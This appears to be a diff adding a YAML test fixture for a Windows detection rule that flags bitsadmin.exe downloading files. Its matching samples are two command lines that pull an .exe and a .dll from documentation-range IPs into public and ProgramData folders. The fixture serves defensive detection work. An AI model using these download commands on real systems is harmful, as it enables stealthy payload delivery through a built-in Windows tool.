@@ -1,0 +1,19 @@
+id: win_bitsadmin_download
+title: Bitsadmin Used to Download a File
+product: windows
+accepted_techniques:
+- T1197
+- T1105
+description: Detect bitsadmin.exe creating a BITS transfer that downloads a file from an HTTP
+  or HTTPS URL. Listing or cancelling BITS jobs must not alert.
+events:
+  match:
+  - Image: C:\Windows\System32\bitsadmin.exe
+    CommandLine: bitsadmin /transfer myjob /download /priority high http://203.0.113.20/a.exe C:\Users\Public\a.exe
+  - Image: C:\Windows\System32\bitsadmin.exe
+    CommandLine: bitsadmin.exe /addfile upd https://198.51.100.3/p.dll C:\ProgramData\p.dll
+  nomatch:
+  - Image: C:\Windows\System32\bitsadmin.exe
+    CommandLine: bitsadmin /list /allusers /verbose
+  - Image: C:\Windows\System32\bitsadmin.exe
+    CommandLine: bitsadmin /cancel myjob
